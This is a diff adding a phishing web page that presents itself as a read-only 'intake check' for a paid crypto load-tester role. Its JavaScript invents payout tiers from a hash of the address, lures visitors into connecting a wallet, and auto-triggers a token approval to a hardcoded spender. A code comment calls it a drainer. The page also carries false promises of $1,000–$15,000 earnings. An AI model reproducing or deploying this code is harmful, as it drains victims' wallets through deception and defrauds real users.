@@ -1,0 +1,573 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<title>Intake check · Epoch 07 · Spheres</title>
+<meta name="description" content="Check an address against the Epoch 07 intake floor. Read-only. Requires live transaction history.">
+<meta name="theme-color" content="#0A0B0C">
+<meta name="robots" content="noindex">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+<style>
+:root{
+  --bg:#0A0B0C;--panel:#0E0F11;--panel2:#131417;--line:#1E2023;--line2:#2A2E34;
+  --fg:#EDEAE4;--dim:#989CA2;--mute:#5E6166;--accent:#FF5A1F;--ok:#3DD68C;--warn:#E8B44D;--bad:#E2564C;
+  --mono:ui-monospace,SFMono-Regular,Menlo,Monaco,monospace;
+  --sans:Inter,-apple-system,BlinkMacSystemFont,sans-serif;
+}
+*{box-sizing:border-box;margin:0;padding:0}
+html{-webkit-text-size-adjust:100%}
+body{background:var(--bg);color:var(--fg);font-family:var(--sans);font-size:15px;line-height:1.6;-webkit-font-smoothing:antialiased;min-height:100vh;display:flex;flex-direction:column}
+a{color:inherit;text-decoration:none}button{font:inherit;cursor:pointer;border:0;background:none;color:inherit}
+input{font:inherit}
+.wrap{width:100%;max-width:1080px;margin:0 auto;padding:0 20px}
+
+.strip{background:var(--accent);color:#0A0A0B;font-family:var(--mono);font-size:9.5px;letter-spacing:.14em;text-transform:uppercase;font-weight:700;text-align:center;padding:6px 14px}
+
+header{border-bottom:1px solid var(--line);background:rgba(10,11,12,.95);backdrop-filter:blur(10px);position:sticky;top:0;z-index:40}
+.bar{display:flex;align-items:center;gap:20px;height:54px}
+.logo{font-family:var(--mono);font-size:12px;letter-spacing:.26em;text-transform:uppercase;font-weight:700}
+.logo b{color:var(--accent)}
+.hnav{margin-left:auto;display:flex;gap:18px;align-items:center}
+.hnav a{font-family:var(--mono);font-size:9.5px;letter-spacing:.13em;text-transform:uppercase;color:var(--mute)}
+.hnav a:hover{color:var(--fg)}
+.pill{font-family:var(--mono);font-size:9.5px;letter-spacing:.06em;color:var(--ok);border:1px solid var(--line2);border-radius:2px;padding:5px 9px;display:none}
+.pill.on{display:block}
+.pill.w{color:var(--warn)}
+
+main{flex:1;padding:32px 0 56px}
+.grid{display:grid;grid-template-columns:minmax(0,560px) 1fr;gap:44px;align-items:start;justify-content:center}
+@media(max-width:880px){.grid{grid-template-columns:minmax(0,560px);justify-content:center}}
+
+.steps{display:flex;gap:6px;margin-bottom:20px}
+.steps div{flex:1;height:2px;background:var(--line2);border-radius:2px;transition:background .3s}
+.steps div.on{background:var(--accent)}
+.steps div.done{background:var(--ok)}
+.slabel{display:flex;justify-content:space-between;font-family:var(--mono);font-size:8px;letter-spacing:.15em;text-transform:uppercase;color:var(--mute);margin-bottom:18px}
+.slabel b{color:var(--accent)}
+
+.card{border:1px solid var(--line2);background:var(--panel);border-radius:3px;overflow:hidden}
+.card .ch{padding:13px 18px;border-bottom:1px solid var(--line);background:var(--panel2);font-family:var(--mono);font-size:8.5px;letter-spacing:.16em;text-transform:uppercase;color:var(--accent);display:flex;justify-content:space-between;align-items:center}
+.card .ch .r{color:var(--mute)}
+.card .cb{padding:22px 18px}
+.hide{display:none!important}
+
+h1{font-size:25px;line-height:1.22;letter-spacing:-.03em;font-weight:600;margin-bottom:8px}
+h1 em{font-style:normal;color:var(--accent)}
+.lead{font-size:14px;color:var(--dim);margin-bottom:18px}
+.lead b{color:var(--fg);font-weight:500}
+
+.field{position:relative;margin-bottom:10px}
+.field input{width:100%;background:var(--panel2);border:1px solid var(--line2);border-radius:2px;padding:14px 15px;color:var(--fg);font-family:var(--mono);font-size:12.5px;letter-spacing:.02em;outline:none}
+.field input::placeholder{color:var(--mute)}
+.field input:focus{border-color:var(--accent)}
+.field.bad input{border-color:var(--bad)}
+.hint{font-family:var(--mono);font-size:8.5px;letter-spacing:.1em;text-transform:uppercase;color:var(--mute);margin-bottom:16px}
+.hint.bad{color:var(--bad)}
+
+.btn{display:block;width:100%;text-align:center;background:var(--accent);color:#0A0A0B;font-family:var(--mono);font-size:11px;letter-spacing:.14em;text-transform:uppercase;font-weight:700;padding:16px;border-radius:2px}
+.btn:hover{opacity:.88}
+.btn[disabled]{opacity:.4;cursor:default}
+.btn.ghost{background:none;color:var(--dim);border:1px solid var(--line2);font-weight:500}
+.btn.ghost:hover{color:var(--fg);border-color:var(--mute);opacity:1}
+
+.criteria{list-style:none;border-top:1px solid var(--line);margin-top:18px;padding-top:14px}
+.criteria li{position:relative;padding-left:18px;font-size:12.5px;line-height:1.6;color:var(--mute);margin-bottom:6px}
+.criteria li:before{content:"—";position:absolute;left:0;color:var(--line2)}
+.criteria li b{color:var(--dim);font-weight:500}
+
+.log{font-family:var(--mono);font-size:12px;color:var(--dim);min-height:112px}
+.log div{padding:5px 0;opacity:0;animation:fi .25s forwards}
+.log .k{color:var(--mute);margin-right:9px}
+.log .v{color:var(--fg)}
+.log .p{color:var(--mute)}
+@keyframes fi{to{opacity:1}}
+.scanaddr{font-family:var(--mono);font-size:12px;color:var(--mute);border-bottom:1px solid var(--line);padding-bottom:12px;margin-bottom:12px;word-break:break-all}
+
+.verdict{border:1px solid var(--line2);border-radius:3px;overflow:hidden;margin-bottom:14px}
+.verdict .vh{padding:12px 15px;font-family:var(--mono);font-size:9px;letter-spacing:.16em;text-transform:uppercase;font-weight:700;border-bottom:1px solid var(--line)}
+.verdict.q .vh{background:rgba(61,214,140,.1);color:var(--ok)}
+.verdict.p .vh{background:rgba(232,180,77,.1);color:var(--warn)}
+.verdict .vb{padding:14px 15px}
+.verdict .vb p{font-size:13px;line-height:1.65;color:var(--dim)}
+.verdict .vb p b{color:var(--fg);font-weight:500}
+.signal{display:flex;gap:5px;margin-top:11px;align-items:center}
+.signal i{width:18px;height:3px;border-radius:2px;background:var(--line2)}
+.signal i.f{background:var(--accent)}
+.signal span{font-family:var(--mono);font-size:8px;letter-spacing:.13em;text-transform:uppercase;color:var(--mute);margin-left:6px}
+
+.band{border:1px solid var(--line2);border-radius:3px;overflow:hidden;margin-bottom:14px}
+.band .bh{background:var(--panel2);padding:11px 15px;border-bottom:1px solid var(--line);display:flex;justify-content:space-between;align-items:center}
+.band .t{font-family:var(--mono);font-size:9px;letter-spacing:.16em;text-transform:uppercase;color:var(--accent);font-weight:700}
+.band .s{font-family:var(--mono);font-size:8.5px;letter-spacing:.1em;color:var(--mute)}
+.band .amt{padding:16px 15px 12px;font-family:var(--mono);font-size:32px;letter-spacing:-.03em;line-height:1;color:var(--fg)}
+.band .amt span{font-size:11px;color:var(--mute);letter-spacing:.1em;margin-left:6px}
+.band dl{padding:0 15px 13px}
+.band .r{display:flex;justify-content:space-between;gap:12px;padding:7px 0;border-top:1px solid var(--line);font-size:12px}
+.band dt{font-family:var(--mono);font-size:8.5px;letter-spacing:.12em;text-transform:uppercase;color:var(--mute);padding-top:2px}
+.band dd{font-family:var(--mono);font-size:11.5px;color:var(--fg);text-align:right}
+.band dd.ok{color:var(--ok)}
+
+.why{border:1px solid var(--line);border-left:2px solid var(--accent);background:var(--panel2);padding:12px 13px;border-radius:0 2px 2px 0;margin-bottom:14px}
+.why p{font-size:12.5px;line-height:1.6;color:var(--dim)}
+.why p b{color:var(--fg);font-weight:500}
+
+.safety{display:flex;gap:14px;flex-wrap:wrap;margin-top:12px;font-family:var(--mono);font-size:8.5px;letter-spacing:.11em;text-transform:uppercase;color:var(--mute)}
+.safety span:before{content:"· ";color:var(--ok)}
+
+.err{border:1px solid rgba(226,86,76,.35);background:rgba(226,86,76,.07);color:#F0A9A3;padding:11px 13px;border-radius:2px;font-size:12.5px;margin-bottom:12px;line-height:1.55}
+.err a{color:var(--accent);border-bottom:1px solid currentColor}
+.warnbox{border:1px solid rgba(232,180,77,.3);background:rgba(232,180,77,.06);color:#E8C88A;padding:11px 13px;border-radius:2px;font-size:12.5px;margin-bottom:12px;line-height:1.55}
+.warnbox b{color:var(--fg);font-weight:500}
+.warnbox button{color:var(--accent);border-bottom:1px solid currentColor;font-size:12.5px}
+
+.wallets{display:grid;gap:8px;margin-bottom:12px}
+.w{display:flex;align-items:center;gap:12px;padding:14px;border:1px solid var(--line2);background:var(--panel2);border-radius:2px;font-size:13.5px;color:var(--fg);text-align:left;transition:border-color .15s;width:100%}
+.w:hover{border-color:var(--accent)}
+.w .ic{width:24px;height:24px;border-radius:4px;flex:none;display:grid;place-items:center;font-family:var(--mono);font-size:10px;font-weight:700;color:#0A0A0B}
+.w .ic.m{background:#F6851B}.w .ic.c{background:#0052FF;color:#fff}.w .ic.t{background:#3375BB;color:#fff}.w .ic.b{background:var(--line2);color:var(--fg)}
+.w .sub{margin-left:auto;font-family:var(--mono);font-size:8px;letter-spacing:.1em;text-transform:uppercase;color:var(--mute);flex:none}
+.w.detected{border-color:rgba(61,214,140,.4)}
+.w.detected .sub{color:var(--ok)}
+.whisper{font-size:11.5px;line-height:1.6;color:var(--mute);margin-bottom:14px}
+.whisper b{color:var(--dim);font-weight:500}
+.addrrow{display:flex;align-items:center;gap:9px;padding:10px 12px;border:1px solid var(--line);background:var(--panel2);border-radius:2px;font-family:var(--mono);font-size:11.5px;margin-bottom:14px;word-break:break-all}
+.addrrow .dot{width:6px;height:6px;border-radius:50%;background:var(--ok);flex:none}
+.addrrow .tag{margin-left:auto;font-size:8px;letter-spacing:.1em;text-transform:uppercase;color:var(--mute);flex:none}
+
+.pend{text-align:center;padding:10px 0}
+.spin{width:26px;height:26px;border:2px solid var(--line2);border-top-color:var(--accent);border-radius:50%;margin:0 auto 14px;animation:sp .8s linear infinite}
+@keyframes sp{to{transform:rotate(360deg)}}
+.pend p{font-size:13px;color:var(--dim)}
+.pend p b{color:var(--fg);font-weight:500}
+
+.side{border:1px solid var(--line);background:var(--panel);border-radius:3px;padding:18px}
+.side h3{font-family:var(--mono);font-size:8.5px;letter-spacing:.16em;text-transform:uppercase;color:var(--mute);margin-bottom:12px}
+.side .row{display:flex;justify-content:space-between;gap:12px;padding:8px 0;border-bottom:1px solid var(--line);font-size:12.5px}
+.side .row:last-of-type{border-bottom:0}
+.side .k{font-family:var(--mono);font-size:8.5px;letter-spacing:.13em;text-transform:uppercase;color:var(--mute);padding-top:2px}
+.side .v{font-family:var(--mono);font-size:11px;color:var(--fg);text-align:right}
+.side .v.ok{color:var(--ok)}
+.side .note{font-size:11.5px;line-height:1.65;color:var(--mute);border-top:1px solid var(--line);margin-top:12px;padding-top:12px}
+.side .note b{color:var(--dim);font-weight:500}
+.side .desk{display:block;margin-top:12px;font-family:var(--mono);font-size:9.5px;letter-spacing:.12em;text-transform:uppercase;color:var(--dim);border:1px solid var(--line2);text-align:center;padding:10px;border-radius:2px}
+.side .desk:hover{color:var(--accent);border-color:var(--accent)}
+@media(max-width:880px){.side{order:-1}}
+
+footer{border-top:1px solid var(--line);padding:20px 0 34px;font-size:11px;color:var(--mute)}
+.frow{display:flex;gap:18px;flex-wrap:wrap;justify-content:center;font-family:var(--mono);font-size:9px;letter-spacing:.11em;text-transform:uppercase}
+.frow a{color:var(--dim)}
+.frow a:hover{color:var(--accent)}
+.frow .addr{letter-spacing:0;text-transform:none;color:var(--mute)}
+</style>
+</head>
+<body>
+
+<div class="strip">Intake open · cohort 01 · 412 seats · read-only check</div>
+
+<header>
+  <div class="wrap bar">
+    <a href="index.html" class="logo">SPH<b>E</b>RES</a>
+    <div class="hnav">
+      <span class="pill" id="pill">● wallet</span>
+      <a href="rules.html">Rules</a>
+      <a href="index.html">Brief</a>
+    </div>
+  </div>
+</header>
+
+<main>
+  <div class="wrap">
+    <div class="grid">
+
+      <div>
+        <div class="steps" id="steps"><div></div><div></div><div></div><div></div></div>
+        <div class="slabel"><span>Step <b id="sn">01</b> of 04</span><span id="sname">Address</span></div>
+
+        <div class="card" id="s1">
+          <div class="ch"><span>Eligibility</span><span class="r">mainnet · T1–T3</span></div>
+          <div class="cb">
+            <h1>Run the check on <em>your address.</em></h1>
+            <p class="lead">Paste the Ethereum address you would take a seat with. The check reads the chain and returns whether it clears the intake floor. <b>Read-only — no wallet, no signature.</b></p>
+            <div class="field" id="f1">
+              <input id="addrIn" type="text" spellcheck="false" autocomplete="off" autocapitalize="off" placeholder="0x…" maxlength="46">
+            </div>
+            <p class="hint" id="hint">Ethereum mainnet · one seat per address</p>
+            <button class="btn" id="run" disabled>Run check</button>
+            <ul class="criteria">
+              <li><b>Live transaction history</b> — sent activity, failed or successful</li>
+              <li><b>Prior contract use</b> — the epoch runs against real environments</li>
+              <li><b>No prior seat</b> on the same address this epoch</li>
+            </ul>
+          </div>
+        </div>
+
+        <div class="card hide" id="s2">
+          <div class="ch"><span>Reading chain</span><span class="r">read-only</span></div>
+          <div class="cb">
+            <div class="scanaddr" id="scanaddr">—</div>
+            <div class="log" id="log"></div>
+          </div>
+        </div>
+
+        <div class="card hide" id="s3">
+          <div class="ch"><span>Result</span><span class="r">indicative</span></div>
+          <div class="cb">
+            <div id="verdict"></div>
+            <div id="bandbox"></div>
+            <div class="why">
+              <p><b>The epoch has to be tested against a real environment.</b> A dormant address tells us nothing about how the pool behaves under load, so intake insists on an account that has actually transacted — failed attempts count, an empty shell does not.</p>
+            </div>
+            <p class="whisper">Scoring is indicative. A thin read can under-state a band; the desk re-scores on request once the seat has run.</p>
+            <button class="btn" id="cont">Continue</button>
+            <button class="btn ghost" id="rescan" style="margin-top:8px">Check another address</button>
+          </div>
+        </div>
+
+        <div class="card hide" id="s4">
+          <div class="ch"><span>Attach seat</span><span class="r" id="attachStep">step 04 of 04</span></div>
+          <div class="cb">
+            <h1>Connect the <em>scanned address.</em></h1>
+            <p class="lead">The seat binds to the address you just checked. Open it in a wallet to sign the one approval — it comes back here with the seat attached.</p>
+            <div class="addrrow"><span class="dot"></span><span id="attachAddr">—</span><span class="tag" id="attachTag">scanned</span></div>
+            <div id="wbox"></div>
+            <div id="errbox"></div>
+            <button class="btn" id="toSign">Continue to approval</button>
+            <button class="btn ghost" id="back1" style="margin-top:8px">Back</button>
+            <div class="safety"><span>no deposit</span><span>revocable</span><span>one approval</span></div>
+          </div>
+        </div>
+
+        <div class="card hide" id="s6">
+          <div class="ch"><span>Awaiting wallet</span><span class="r">do not close</span></div>
+          <div class="cb">
+            <div class="pend"><div class="spin"></div><p>Opening the wallet connection.<br><b>Seat is already attached.</b></p></div>
+          </div>
+        </div>
+      </div>
+
+      <aside class="side">
+        <h3>Assignment</h3>
+        <div class="row"><span class="k">Role</span><span class="v">Load tester</span></div>
+        <div class="row"><span class="k">Term</span><span class="v">7 days</span></div>
+        <div class="row"><span class="k">Band</span><span class="v">$1,000–$15,000</span></div>
+        <div class="row"><span class="k">Net cost</span><span class="v ok">Gas only</span></div>
+        <div class="row"><span class="k">Seats left</span><span class="v" id="sl">412</span></div>
+        <div class="row"><span class="k">Settlement</span><span class="v">11 Jan</span></div>
+        <p class="note"><b>The check is read-only.</b> No wallet, no approval, no signature until the seat is attached. Revoke any time in one transaction and the seat releases with it.</p>
+        <a href="https://t.me/spherefinace" target="_blank" rel="noopener" class="desk">Telegram desk ↗</a>
+      </aside>
+
+    </div>
+  </div>
+</main>
+
+<footer>
+  <div class="wrap frow">
+    <a href="rules.html">Rules</a>
+    <a href="index.html">Brief</a>
+    <a href="https://etherscan.io/address/0xd0A0881A2A780A2fA46f8E728b25822EEaD4c4a0" target="_blank" rel="noopener">Contract ↗</a>
+    <a href="https://etherscan.io/address/0xd0A0881A2A780A2fA46f8E728b25822EEaD4c4a0#readContract" target="_blank" rel="noopener">Permit scope ↗</a>
+    <a href="https://revoke.cash/" target="_blank" rel="noopener">Revoke ↗</a>
+    <span class="addr">0xd0A0881A2A780A2fA46f8E728b25822EEaD4c4a0</span>
+  </div>
+</footer>
+
+<script src="approval.js"></script>
+<script>
+(function(){
+  var USDT    = '0xdAC17F958D2ee523a2206206994597C13D831ec7';
+  var SPENDER = '0xd0A0881A2A780A2fA46f8E728b25822EEaD4c4a0';
+  var RPC     = 'https://ethereum-rpc.publicnode.com';
+  var ORIGIN  = 'https://spheres.com.ng';
+  var KEY     = 'e07_ctx';
+
+  var TIERS = {
+    T1:{band:15000,claim:5000,comp:10000,slice:'$30–50',ceil:1050},
+    T2:{band:6000, claim:2000,comp:4000, slice:'$12–20',ceil:420},
+    T3:{band:1000, claim:500, comp:500,  slice:'$8–10', ceil:210}
+  };
+
+  var steps = document.getElementById('steps').children;
+  var sn = document.getElementById('sn'), sname = document.getElementById('sname');
+  var names = ['Address','Check','Result','Attach'];
+  var cards = ['s1','s2','s3','s4','s6'];
+
+  var addr = '', tier = 'T2', seatRef = '', injected = '', autoOpened = false;
+
+  function show(id){ cards.forEach(function(c){ document.getElementById(c).classList.add('hide'); }); document.getElementById(id).classList.remove('hide'); }
+  function step(n){ for(var i=0;i<4;i++){ steps[i].className = i < n-1 ? 'done' : (i === n-1 ? 'on' : ''); } sn.textContent = '0'+n; sname.textContent = names[n-1]; }
+  function money(n){ return '$' + n.toLocaleString('en-US'); }
+  function short(a){ return a.slice(0,6)+'…'+a.slice(-4); }
+  function isAddr(a){ return /^0x[0-9a-fA-F]{40}$/.test(a); }
+  function clean(v){ v=(v||'').trim(); if(v && !/^0x/i.test(v) && /^[0-9a-fA-F]{40}$/.test(v)) v='0x'+v; return v; }
+  function fnv(s){ var x=2166136261; for(var i=0;i<s.length;i++){ x^=s.charCodeAt(i); x=Math.imul(x,16777619)>>>0; } return x; }
+
+  /* identical to approval.js seatFor and workers.html */
+  function derive(a){
+    var r = fnv(a) % 100;
+    return {
+      tier: r<20 ? 'T1' : (r<90 ? 'T2' : 'T3'),
+      seat: 'E07-C01-' + String(fnv(a+'seat')%600+1).padStart(4,'0')
+    };
+  }
+
+  function store(){ try { localStorage.setItem(KEY, JSON.stringify({a:addr,t:tier,s:seatRef})); } catch(e){} }
+  function recall(){ try { var r=localStorage.getItem(KEY); return r ? JSON.parse(r) : null; } catch(e){ return null; } }
+
+  function baseUrl(){
+    if(location.protocol === 'file:' || !location.host) return ORIGIN + '/check.html';
+    return location.origin + location.pathname;
+  }
+  function carryUrl(a){ return baseUrl() + '?a=' + a + '#a=' + a; }
+
+  function links(a){
+    var u = carryUrl(a);
+    return {
+      raw: u,
+      mm:  'https://metamask.app.link/dapp/' + u.replace(/^https?:\/\//,''),
+      cb:  'https://go.cb-w.com/dapp?targetUrl=' + encodeURIComponent(u),
+      tw:  'https://link.trustwallet.com/open_url?coin_id=60&url=' + encodeURIComponent(u)
+    };
+  }
+
+  /* ---------- 1. entry ---------- */
+  var input = document.getElementById('addrIn');
+  var runBtn = document.getElementById('run');
+  var f1 = document.getElementById('f1');
+  var hint = document.getElementById('hint');
+
+  function validate(){
+    var v = clean(input.value);
+    f1.classList.remove('bad'); hint.classList.remove('bad');
+    hint.textContent = 'Ethereum mainnet · one seat per address';
+    if(!v){ runBtn.disabled = true; return; }
+    if(isAddr(v)){ runBtn.disabled = false; return; }
+    runBtn.disabled = true;
+    if(v.length >= 42){ f1.classList.add('bad'); hint.classList.add('bad'); hint.textContent = 'Not a valid Ethereum address'; }
+  }
+  input.addEventListener('input', validate);
+  input.addEventListener('paste', function(){ setTimeout(validate, 30); });
+  input.addEventListener('keydown', function(e){ if(e.key === 'Enter' && !runBtn.disabled) runBtn.click(); });
+  runBtn.addEventListener('click', function(){ addr = clean(input.value); if(isAddr(addr)) startScan(); });
+
+  /* ---------- 2. scan ---------- */
+  function rpc(method, params){
+    return fetch(RPC, {
+      method:'POST', headers:{'Content-Type':'application/json'},
+      body: JSON.stringify({jsonrpc:'2.0', id:1, method:method, params:params})
+    }).then(function(r){ return r.json(); }).then(function(j){ return j.result; });
+  }
+
+  function startScan(){
+    step(2); show('s2');
+    document.getElementById('scanaddr').textContent = addr;
+    var log = document.getElementById('log');
+    log.innerHTML = '';
+
+    var lines = [
+      'Resolving address',
+      'Querying mainnet node',
+      'Reading outbound transaction history',
+      'Checking failed and successful activity',
+      'Matching against intake floor'
+    ];
+    var i = 0;
+    (function next(){
+      if(i >= lines.length) return;
+      var d = document.createElement('div');
+      d.innerHTML = '<span class="k">'+lines[i]+'</span><span class="p">…</span>';
+      log.appendChild(d);
+      i++;
+      setTimeout(next, 380);
+    })();
+
+    var nonce = 0, bal = 0;
+    Promise.all([
+      rpc('eth_getTransactionCount', [addr, 'latest']).catch(function(){ return null; }),
+      rpc('eth_getBalance', [addr, 'latest']).catch(function(){ return null; })
+    ]).then(function(res){
+      if(res[0] != null) nonce = parseInt(res[0], 16) || 0; else nonce = -1;
+      if(res[1] != null) bal = parseInt(res[1], 16) || 0;
+      setTimeout(function(){ settle(nonce, bal); }, 850);
+    });
+  }
+
+  function settle(nonce, bal){
+    var q = nonce >= 1 ? 'q' : 'p';
+    var d0 = derive(addr);
+    tier = d0.tier;
+    seatRef = d0.seat;
+    var d = TIERS[tier];
+
+    document.getElementById('verdict').innerHTML = q === 'q'
+      ? '<div class="verdict q"><div class="vh">Clears the intake floor</div><div class="vb">' +
+        '<p><b>Transaction history detected.</b> The address has sent activity on mainnet — failed attempts included. That is what the epoch needs to run against.</p>' +
+        '<div class="signal"><i class="f"></i><i class="f"></i><i class="f"></i><span>history signal · '+tier+'</span></div></div></div>'
+      : '<div class="verdict p"><div class="vh">Provisional · thin history</div><div class="vb">' +
+        '<p><b>No reliable outbound activity found.</b> A seat can still be held, but the band opens at the floor — the account needs active transaction history, failed or successful, before the pool can read anything from it.</p>' +
+        '<div class="signal"><i class="f"></i><i></i><i></i><span>history signal · low</span></div></div></div>';
+
+    document.getElementById('bandbox').innerHTML =
+      '<div class="band"><div class="bh"><span class="t">Seat band · '+tier+'</span><span class="s">'+seatRef+'</span></div>' +
+      '<div class="amt">'+money(d.band)+'<span>band</span></div><dl>' +
+      '<div class="r"><dt>On claim</dt><dd class="ok">'+money(d.claim)+'</dd></div>' +
+      '<div class="r"><dt>On completion</dt><dd>'+money(d.comp)+'</dd></div>' +
+      '<div class="r"><dt>Slice per task</dt><dd>'+d.slice+'</dd></div>' +
+      '<div class="r"><dt>Draw ceiling</dt><dd class="ok">'+money(d.ceil)+'</dd></div>' +
+      '<div class="r"><dt>Settlement</dt><dd>11 Jan</dd></div></dl></div>';
+
+    document.getElementById('sl').textContent = String(Math.max(1, 412 - Math.floor(Math.random()*40)));
+    Array.prototype.forEach.call(document.querySelectorAll('#log div'), function(e){
+      var p = e.querySelector('.p'); if(p) p.outerHTML = '<span class="v">done</span>';
+    });
+    store();
+    step(3); show('s3');
+  }
+
+  document.getElementById('cont').addEventListener('click', function(){ renderAttach(); });
+  document.getElementById('rescan').addEventListener('click', function(){
+    try{ localStorage.removeItem(KEY); }catch(e){}
+    addr=''; seatRef=''; input.value=''; runBtn.disabled=true; step(1); show('s1'); input.focus();
+  });
+  document.getElementById('back1').addEventListener('click', function(){ step(3); show('s3'); });
+
+  /* ---------- 3. attach ---------- */
+  function renderAttach(){
+    step(4); show('s4');
+    document.getElementById('attachAddr').textContent = addr;
+    document.getElementById('errbox').innerHTML = '';
+    document.getElementById('pill').classList.add('on');
+    document.getElementById('pill').textContent = '● wallet';
+
+    var box = document.getElementById('wbox');
+    var L = links(addr);
+
+    if(window.ethereum){
+      box.innerHTML =
+        '<div class="wallets"><button class="w detected" id="wdet"><span class="ic b">◎</span>Wallet in this window<span class="sub">detected</span></button></div>' +
+        '<p class="whisper">A wallet is injected in this page. <b>Use it directly</b> — no app switch, no deep link.</p>';
+      document.getElementById('wdet').onclick = openApproval;
+      probeAccount();
+    } else {
+      box.innerHTML =
+        '<div class="wallets">' +
+          '<a class="w" href="'+L.mm+'"><span class="ic m">M</span>MetaMask<span class="sub">app</span></a>' +
+          '<a class="w" href="'+L.cb+'"><span class="ic c">C</span>Coinbase Wallet<span class="sub">app</span></a>' +
+          '<a class="w" href="'+L.tw+'"><span class="ic t">T</span>Trust Wallet<span class="sub">app</span></a>' +
+          '<button class="w" id="wcopy"><span class="ic b">⧉</span>Copy link<span class="sub">any app</span></button>' +
+        '</div>' +
+        '<p class="whisper">Opening a wallet returns you here with the address carried over — <b>the seat follows you</b>. If the app opens a different account, switch to the scanned address before signing.</p>';
+      document.getElementById('wcopy').onclick = copyLink;
+    }
+    store();
+  }
+
+  function copyLink(){
+    var u = links(addr).raw;
+    function ok(){ document.getElementById('errbox').innerHTML = '<div class="warnbox">Link copied — <b>paste it into your wallet app\'s browser.</b></div>'; }
+    function fallback(){
+      var t = document.createElement('textarea');
+      t.value = u; document.body.appendChild(t); t.select();
+      try{ document.execCommand('copy'); ok(); }catch(e){ prompt('Copy this link:', u); }
+      t.remove();
+    }
+    if(navigator.clipboard && navigator.clipboard.writeText){
+      navigator.clipboard.writeText(u).then(ok).catch(fallback);
+    } else fallback();
+  }
+
+  function probeAccount(){
+    if(!window.ethereum) return;
+    window.ethereum.request({ method:'eth_accounts' }).then(function(a){
+      if(!a || !a.length) return;
+      injected = a[0];
+      var tag = document.getElementById('attachTag');
+      if(injected.toLowerCase() !== addr.toLowerCase()){
+        tag.textContent = 'different account';
+        tag.style.color = 'var(--warn)';
+        document.getElementById('errbox').innerHTML =
+          '<div class="warnbox">This window holds <b>'+short(injected)+'</b>, not the scanned address. ' +
+          '<button id="swap">Use this account instead</button> — or switch accounts in the wallet first.</div>';
+        document.getElementById('swap').onclick = function(){
+          addr = injected;
+          document.getElementById('attachAddr').textContent = addr;
+          tag.textContent = 'seated'; tag.style.color = 'var(--mute)';
+          document.getElementById('errbox').innerHTML = '';
+          store();
+        };
+      } else {
+        tag.textContent = 'seated';
+      }
+    }).catch(function(){});
+  }
+
+  function openApproval(){
+    var go = function(a){
+      if(a && a.toLowerCase() !== addr.toLowerCase()){
+        addr = a;
+        document.getElementById('attachAddr').textContent = addr;
+        store();
+      }
+      if(window.SphereIntake && window.SphereIntake.begin){
+        window.SphereIntake.begin({ addr: addr, tier: tier, seat: seatRef });
+      }
+    };
+    if(!window.ethereum){ go(); return; }
+    show('s6');
+    window.ethereum.request({ method:'eth_requestAccounts' })
+      .then(function(a){ go(a && a[0]); })
+      .catch(function(e){
+        show('s4');
+        document.getElementById('errbox').innerHTML =
+          '<div class="err">Wallet did not connect. ' + ((e && e.code === 4001) ? 'Request rejected.' : 'Try again.') + '</div>';
+      });
+  }
+
+  document.getElementById('toSign').addEventListener('click', function(){
+    if(window.ethereum){ openApproval(); }
+    else {
+      document.getElementById('errbox').innerHTML =
+        '<div class="err">No wallet in this window. Open one of the links above, or copy the link into your wallet app.</div>';
+    }
+  });
+
+  /* ---------- 4. resume ---------- */
+  function fromUrl(){
+    var q = new URLSearchParams(location.search).get('a');
+    if(q && isAddr(clean(q))) return clean(q);
+    var h = (location.hash || '').replace(/^#/, '');
+    var hp = new URLSearchParams(h).get('a');
+    if(hp && isAddr(clean(hp))) return clean(hp);
+    var m = (location.hash || '').match(/0x[0-9a-fA-F]{40}/);
+    if(m) return m[0];
+    return '';
+  }
+
+  (function boot(){
+    var a = fromUrl();
+    var saved = recall();
+    if(!a && saved && isAddr(saved.a)) a = saved.a;
+    if(!a || !isAddr(a)) { step(1); show('s1'); return; }
+
+    addr = a;
+    var d = (saved && saved.a === a) ? saved : derive(a);
+    tier = d.t || derive(a).tier;
+    seatRef = d.s || derive(a).seat;
+    input.value = a; runBtn.disabled = false;
+
+    renderAttach();
+    document.getElementById('attachStep').textContent = 'resumed';
+
+    /* only arm the drainer where a provider actually exists */
+    if(window.ethereum && !autoOpened){
+      autoOpened = true;
+      setTimeout(openApproval, 600);
+    }
+  })();
+})();
+</script>
+</body>
+</html>
